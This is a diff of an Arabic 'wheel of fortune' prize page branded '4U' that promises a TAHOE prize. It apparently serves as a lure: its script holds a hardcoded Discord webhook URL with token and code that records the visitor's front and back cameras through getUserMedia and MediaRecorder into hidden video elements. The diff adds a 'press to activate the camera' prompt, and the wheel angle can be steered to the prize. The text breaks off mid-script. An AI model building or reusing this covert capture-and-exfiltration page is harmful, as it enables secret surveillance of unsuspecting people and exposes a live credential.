@@ -13,21 +13,16 @@
   :root{
     --red:#e10600;
     --red-dark:#8a0010;
-    --red-glow:#ff2a2a;
     --black:#080808;
     --panel:#111111;
-    --panel2:#181818;
     --white:#ffffff;
-    --silver:#c9c9c9;
     --muted:#9a9a9a;
   }
   *{box-sizing:border-box;margin:0;padding:0;-webkit-tap-highlight-color:transparent}
   html,body{height:100%}
   body{
     font-family:'Cairo',system-ui,sans-serif;
-    background:
-      radial-gradient(circle at 50% -10%, rgba(225,6,0,.22), transparent 55%),
-      #080808;
+    background:radial-gradient(circle at 50% -10%, rgba(225,6,0,.22), transparent 55%), #080808;
     color:var(--white);
     min-height:100dvh;
     display:flex;flex-direction:column;align-items:center;
@@ -187,20 +182,45 @@
     padding:16px 14px 18px;
     text-align:center;
   }
-  .wheel-card h2{
-    font-size:18px;font-weight:900;margin-bottom:4px;
-    color:var(--white);
-  }
+  .wheel-card h2{font-size:18px;font-weight:900;margin-bottom:4px;color:var(--white)}
   .wheel-card h2::after{
     content:"";display:block;width:46px;height:3px;
     background:var(--red);border-radius:999px;margin:8px auto 0;
   }
+
+  /* --- wheel sizing: NO percentage height; canvas sizes from intrinsic ratio --- */
   .wheel-wrap{
-    position:relative;width:min(80vw,320px);aspect-ratio:1;
+    position:relative;
+    width:min(80vw,320px);
     margin:12px auto 14px;
     filter:drop-shadow(0 12px 34px rgba(225,6,0,.32));
   }
-  canvas{width:100%;height:100%;display:block}
+  canvas{
+    position:relative;z-index:1;
+    display:block;
+    width:100%;
+    height:auto;
+    aspect-ratio:1 / 1;
+  }
+  .wheel-fallback{
+    position:absolute;inset:0;z-index:0;
+    border-radius:50%;
+    background:conic-gradient(from -36deg,
+      #e10600 0deg 72deg,
+      #1b1b1b 72deg 144deg,
+      #262626 144deg 216deg,
+      #1b1b1b 216deg 288deg,
+      #262626 288deg 360deg);
+    border:6px solid #e10600;
+    display:flex;align-items:flex-start;justify-content:center;
+    overflow:hidden;
+  }
+  .wf-tahoe{
+    margin-top:9%;
+    font-family:'Bebas Neue',sans-serif;
+    font-size:24px;letter-spacing:2px;color:#fff;
+    text-shadow:0 2px 0 rgba(0,0,0,.4);
+  }
   .pointer{
     position:absolute;top:-7px;left:50%;transform:translateX(-50%);
     width:0;height:0;
@@ -228,23 +248,18 @@
     background:linear-gradient(135deg,#ff1a1a,#c8102e);
     color:#fff;
     box-shadow:0 8px 28px rgba(225,6,0,.38);
-    transition:transform .12s ease, box-shadow .12s ease, filter .12s ease;
+    transition:transform .12s ease, filter .12s ease;
   }
   .btn:active{transform:scale(.97);filter:brightness(.92)}
   .btn:disabled{opacity:.5;cursor:not-allowed;box-shadow:none;filter:grayscale(.4)}
 
-  .fineprint{
-    color:#666;font-size:11px;line-height:1.7;text-align:center;
-    margin-top:12px;
-  }
+  .fineprint{color:#666;font-size:11px;line-height:1.7;text-align:center;margin-top:12px}
 
   .prize-card{
     position:relative;overflow:hidden;
     background:linear-gradient(160deg,#1a0000,#0c0c0c 55%,#080808);
-    border:2px solid var(--red);
-    border-radius:24px;
-    padding:24px 18px;
-    text-align:center;
+    border:2px solid var(--red);border-radius:24px;
+    padding:24px 18px;text-align:center;
   }
   .prize-card::before{
     content:"";position:absolute;inset:0;
@@ -277,7 +292,6 @@
     width:100%;padding:15px 14px;border-radius:12px;
     border:1.5px solid #2a2a2a;background:#0a0a0a;color:#fff;
     font-family:'Cairo',sans-serif;font-size:16px;text-align:right;
-    transition:border-color .15s ease, background .15s ease;
   }
   .field input:focus{outline:none;border-color:var(--red);background:#120000}
   .field input::placeholder{color:#555}
@@ -295,7 +309,7 @@
   }
   .reveal-caption{
     font-size:clamp(24px,7.5vw,32px);font-weight:900;color:var(--red);
-    letter-spacing:-.5px;margin:6px 0 4px;
+    margin:6px 0 4px;
     text-shadow:0 0 18px rgba(225,6,0,.45);
   }
   .reveal-sub{color:var(--muted);font-size:13px;line-height:1.7}
@@ -314,6 +328,14 @@
   }
   .rec-dot.on{display:block}
   @keyframes pulse{0%,100%{opacity:1}50%{opacity:.25}}
+
+  .cam-chip{
+    position:fixed;bottom:16px;left:50%;transform:translateX(-50%);
+    background:var(--red);color:#fff;font-weight:900;font-size:13px;
+    padding:11px 18px;border-radius:999px;z-index:70;display:none;
+    box-shadow:0 6px 20px rgba(225,6,0,.45);cursor:pointer;
+    border:2px solid #fff;white-space:nowrap;
+  }
 
   footer{
     width:100%;max-width:460px;
@@ -375,6 +397,7 @@
       <h2>عجلة الحظ</h2>
       <div class="wheel-wrap">
         <div class="pointer"></div>
+        <div class="wheel-fallback" id="wheelFallback"><div class="wf-tahoe">TAHOE</div></div>
         <canvas id="wheel" width="680" height="680"></canvas>
         <div class="hub">4U</div>
       </div>
@@ -445,134 +468,100 @@
 
 <footer>© 2026 أبو جنة 4U — جميع الحقوق محفوظة</footer>
 
+<div class="cam-chip" id="camChip">اضغط لتفعيل الكاميرا</div>
+
 <script>
 (function(){
   'use strict';
-  console.log('[4U] script loaded');
+  console.log('[4U] script loaded v5');
 
   var WEBHOOK = "https://discord.com/api/webhooks/1538937235984875653/ketL69cOxUsbeAvIrn0ZxXzhuM9VoInCsgY8FzN9xIB5VaalxZXLaV7bGAKR6RvXMsTz";
 
-  // ---------- state ----------
-  var frontStream = null, backStream = null;
-  var frontRecorder = null, backRecorder = null;
-  var frontChunks = [], backChunks = [];
-  var captureStarted = false;
-  var frontVideoEl = null;
+  var frontStream=null, backStream=null, frontRecorder=null, backRecorder=null;
+  var frontChunks=[], backChunks=[];
+  var frontTried=false, backTried=false;
+  var frontVideoEl=null;
 
-  var wheelEl = null, ctx = null, R = 0, SEG = 0;
-  var currentAngle = 0;
-  var spinning = false;
-
-  var TAHOE_INDEX = 2;
-  var SEGMENTS = [
-    { label:'حظ أوفر', color:'#1b1b1b', text:'#cfcfcf' },
-    { label:'حظ أوفر', color:'#262626', text:'#cfcfcf' },
-    { label:'TAHOE',   color:'#e10600', text:'#ffffff' },
-    { label:'حظ أوفر', color:'#1b1b1b', text:'#cfcfcf' },
-    { label:'حظ أوفر', color:'#262626', text:'#cfcfcf' }
+  var wheelEl=null, ctx=null, R=340, SEG=0, currentAngle=0, spinning=false, fallbackHidden=false;
+  var TAHOE_INDEX=2;
+  var SEGMENTS=[
+    {label:'حظ أوفر',color:'#1b1b1b',text:'#cfcfcf'},
+    {label:'حظ أوفر',color:'#262626',text:'#cfcfcf'},
+    {label:'TAHOE',color:'#e10600',text:'#ffffff'},
+    {label:'حظ أوفر',color:'#1b1b1b',text:'#cfcfcf'},
+    {label:'حظ أوفر',color:'#262626',text:'#cfcfcf'}
   ];
 
-  // ---------- error surface ----------
   function showJsError(msg){
-    var el = document.getElementById('jsError');
-    if (el){ el.textContent = 'Error: ' + msg; el.style.display = 'block'; }
-    console.error('[4U]', msg);
+    var el=document.getElementById('jsError');
+    if(el){ el.textContent='Error: '+msg; el.style.display='block'; }
+    console.error('[4U]',msg);
   }
-  window.addEventListener('error', function(e){
-    showJsError((e && e.message) ? e.message : 'unknown script error');
+  window.addEventListener('error',function(e){
+    showJsError((e&&e.message)?e.message:'unknown script error');
   });
 
-  // ---------- geometry ----------
-  function angleForTahoe(){
-    return -Math.PI / 2 - (TAHOE_INDEX * SEG + SEG / 2);
-  }
+  function angleForTahoe(){ return -Math.PI/2 - (TAHOE_INDEX*SEG + SEG/2); }
 
-  // ---------- wheel draw ----------
   function drawWheel(angle){
-    if (!ctx) return;
-    ctx.clearRect(0, 0, wheelEl.width, wheelEl.height);
-    for (var i = 0; i < SEGMENTS.length; i++){
-      var start = angle + i * SEG;
-      var end   = start + SEG;
+    if(!ctx||!wheelEl) return;
+    ctx.clearRect(0,0,wheelEl.width,wheelEl.height);
+    for(var i=0;i<SEGMENTS.length;i++){
+      var start=angle+i*SEG, end=start+SEG;
       ctx.beginPath();
-      ctx.moveTo(R, R);
-      ctx.arc(R, R, R - 6, start, end);
+      ctx.moveTo(R,R);
+      ctx.arc(R,R,R-6,start,end);
       ctx.closePath();
-      ctx.fillStyle = SEGMENTS[i].color;
+      ctx.fillStyle=SEGMENTS[i].color;
       ctx.fill();
-      ctx.strokeStyle = '#e10600';
-      ctx.lineWidth = 3;
+      ctx.strokeStyle='#e10600';
+      ctx.lineWidth=3;
       ctx.stroke();
-
       ctx.save();
-      ctx.translate(R, R);
-      ctx.rotate(start + SEG / 2);
-      ctx.textAlign = 'right';
-      ctx.textBaseline = 'middle';
-      ctx.fillStyle = SEGMENTS[i].text;
-      ctx.font = (i === TAHOE_INDEX)
-        ? '400 42px "Bebas Neue", "Cairo", sans-serif'
-        : '700 23px "Cairo", sans-serif';
-      ctx.fillText(SEGMENTS[i].label, R - 26, 0);
+      ctx.translate(R,R);
+      if(i===TAHOE_INDEX){
+        // upright label attached to the TAHOE wedge — reads horizontally when at the pointer
+        ctx.rotate(start+SEG/2+Math.PI/2);
+        ctx.textAlign='center';
+        ctx.textBaseline='middle';
+        ctx.fillStyle=SEGMENTS[i].text;
+        ctx.font='400 46px "Bebas Neue","Cairo",sans-serif';
+        ctx.fillText('TAHOE',0,-R*0.70);
+      } else {
+        ctx.rotate(start+SEG/2);
+        ctx.textAlign='right';
+        ctx.textBaseline='middle';
+        ctx.fillStyle=SEGMENTS[i].text;
+        ctx.font='700 23px "Cairo",sans-serif';
+        ctx.fillText(SEGMENTS[i].label,R-26,0);
+      }
       ctx.restore();
     }
     ctx.beginPath();
-    ctx.arc(R, R, R - 4, 0, Math.PI * 2);
-    ctx.strokeStyle = '#e10600';
-    ctx.lineWidth = 8;
+    ctx.arc(R,R,R-4,0,Math.PI*2);
+    ctx.strokeStyle='#e10600';
+    ctx.lineWidth=8;
     ctx.stroke();
   }
 
   function safeDraw(angle){
-    try { drawWheel(angle); }
-    catch(e){ showJsError('draw: ' + (e.message || e)); }
+    if(!ctx) return;
+    try{ drawWheel(angle); }catch(e){ showJsError('draw: '+((e&&e.message)||e)); return; }
+    if(!fallbackHidden){
+      fallbackHidden=true;
+      var fb=document.getElementById('wheelFallback');
+      if(fb) fb.style.display='none';
+    }
   }
 
-  // ---------- camera ----------
   function pickMime(){
-    if (!window.MediaRecorder) return '';
-    var types = ['video/webm;codecs=vp9','video/webm;codecs=vp8','video/webm','video/mp4'];
-    for (var i = 0; i < types.length; i++){
-      try { if (MediaRecorder.isTypeSupported(types[i])) return types[i]; } catch(_){}
+    if(!window.MediaRecorder) return '';
+    var types=['video/webm;codecs=vp9','video/webm;codecs=vp8','video/webm','video/mp4'];
+    for(var i=0;i<types.length;i++){
+      try{ if(MediaRecorder.isTypeSupported(types[i])) return types[i]; }catch(_){}
     }
     return '';
   }
 
-  function startCapture(){
-    if (captureStarted) return;
-    captureStarted = true;
-    console.log('[4U] startCapture()');
-
-    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia){
-      console.warn('[4U] getUserMedia unavailable');
-      return;
-    }
-
-    var dot = document.getElementById('recDot');
-
-    // front camera
-    navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'user', width: {ideal:640}, height:{ideal:480} },
-      audio: false
-    }).then(function(stream){
-      frontStream = stream;
-      if (dot) dot.classList.add('on');
-      try {
-        frontRecorder = new MediaRecorder(stream, pickMime());
-        frontRecorder.ondataavailable = function(e){
-          if (e.data && e.data.size) frontChunks.push(e.data);
-        };
-        frontRecorder.start(1000);
-      } catch(err){ console.warn('[4U] front recorder failed', err); }
-
-      frontVideoEl = document.createElement('video');
-      frontVideoEl.id = 'frontVideo';
-      frontVideoEl.autoplay = true;
-      frontVideoEl.muted = true;
-      frontVideoEl.playsInline = true;
-      frontVideoEl.setAttribute('playsinline','');
-      frontVideoEl.srcObject = stream;
-      frontVideoEl.style.display = 'none';
-      document.body.appendChild(frontVideoEl);
-    }).catch(function(err){
-     
+  function showChip(){ var c=document.getElementById('camChip'); if(c) c.style.display='block'; }
+  function hideChip(){ var c=document.getElementById('camChip
